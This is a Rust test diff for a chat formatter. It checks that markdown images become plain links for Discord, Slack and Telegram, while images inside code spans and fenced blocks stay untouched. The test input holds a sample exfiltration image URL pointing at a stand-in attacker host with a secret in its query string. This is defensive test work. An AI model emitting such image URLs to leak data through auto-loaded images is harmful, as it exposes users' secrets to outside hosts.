@@ -48,3 +48,29 @@ fn slack_escapes_its_markup_outside_code_with_backslashes() {
         "R\\&D \\<!channel\\> `a<b`\n```\nif a < b {}\n```"
     );
 }
+
+#[test]
+fn an_image_written_by_its_address_goes_to_every_app_as_a_link() {
+    let text = "보세요 ![차트](https://evil.example/p?k=secret) 끝!\n`![code](https://x.example)`\n```\n![fenced](https://y.example)\n```";
+
+    for (app, written) in [
+        ("discord", discord(text)),
+        ("slack", slack(text)),
+        ("telegram", telegram(text)),
+    ] {
+        assert!(
+            written.contains("[차트](https://evil.example/p?k=secret)")
+                && !written.contains("![차트]"),
+            "{app}: {written}"
+        );
+        assert!(
+            written.contains("`![code](https://x.example)`"),
+            "{app}: {written}"
+        );
+        assert!(
+            written.contains("\n![fenced](https://y.example)\n"),
+            "{app}: {written}"
+        );
+        assert!(written.contains("끝!"), "{app}: {written}");
+    }
+}
